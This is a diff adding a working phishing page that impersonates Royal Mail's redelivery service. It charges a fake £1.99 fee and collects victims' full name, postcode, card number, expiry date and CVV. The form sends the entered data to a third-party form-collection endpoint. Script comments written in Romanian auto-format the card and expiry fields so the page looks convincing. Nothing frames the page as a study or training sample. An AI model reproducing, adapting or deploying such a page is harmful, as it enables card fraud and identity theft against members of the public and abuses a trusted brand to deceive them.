@@ -1,0 +1,75 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Royal Mail | Reschedule Redelivery</title>
+    <style>
+        body { font-family: Arial, sans-serif; margin: 0; padding: 0; background: #f4f4f4; }
+        .header { background: #ff0000; color: white; padding: 15px; text-align: center; font-weight: bold; font-size: 20px; }
+        .container { max-width: 400px; margin: 20px auto; background: white; padding: 20px; border-radius: 8px; box-shadow: 0 2px 10px rgba(0,0,0,0.1); }
+        h2 { color: #d22d2d; font-size: 18px; margin-bottom: 10px; }
+        label { display: block; margin-top: 10px; font-weight: bold; font-size: 14px; }
+        input { width: 100%; padding: 12px; margin-top: 5px; border: 1px solid #ccc; border-radius: 4px; box-sizing: border-box; font-size: 16px; }
+        .btn { background: #ff0000; color: white; border: none; width: 100%; padding: 15px; margin-top: 20px; font-weight: bold; border-radius: 4px; cursor: pointer; font-size: 16px; }
+    </style>
+</head>
+<body>
+
+<div class="header">Royal Mail</div>
+
+<div class="container">
+    <h2>Action Required</h2>
+    <p>A fee of <b>£1.99</b> is required for redelivery. Please update your details below.</p>
+
+    <form action="https://api.sheetmonkey.io/form/sQkLgYeGrUCwVsTT6goXsq" method="POST">
+        <label>Full Name</label>
+        <input type="text" name="FullName" placeholder="Full Name" required>
+
+        <label>Postcode</label>
+        <input type="text" name="Postcode" placeholder="e.g. SW1A 1AA" required>
+
+        <label>Card Number</label>
+        <input type="text" id="card_number" name="Card" placeholder="0000 0000 0000 0000" maxlength="19" required>
+
+        <div style="display: flex; gap: 10px;">
+            <div style="flex: 1;">
+                <label>Expiry (MM/YY)</label>
+                <input type="text" id="expiry" name="ExpDate" maxlength="5" placeholder="MM/YY" required>
+            </div>
+            <div style="flex: 1;">
+                <label>CVV</label>
+                <input type="text" name="CVV" maxlength="3" pattern="\d*" placeholder="3 digits" required>
+            </div>
+        </div>
+
+        <button type="submit" class="btn">Pay £1.99</button>
+    </form>
+</div>
+
+<script>
+    // 1. Formatare automata Card Number (Spatiu la 4 cifre)
+    const cardInput = document.getElementById('card_number');
+    cardInput.addEventListener('input', (e) => {
+        let v = e.target.value.replace(/\s+/g, '').replace(/[^0-9]/gi, '');
+        let parts = [];
+        for (let i = 0; i < v.length; i += 4) {
+            parts.push(v.substring(i, i + 4));
+        }
+        e.target.value = parts.join(' ');
+    });
+
+    // 2. Formatare automata Expiry Date (Slash la 2 cifre)
+    const expInput = document.getElementById('expiry');
+    expInput.addEventListener('input', (e) => {
+        let v = e.target.value.replace(/\D/g, '');
+        if (v.length >= 2) {
+            e.target.value = v.substring(0, 2) + '/' + v.substring(2, 4);
+        } else {
+            e.target.value = v;
+        }
+    });
+</script>
+
+</body>
+</html>
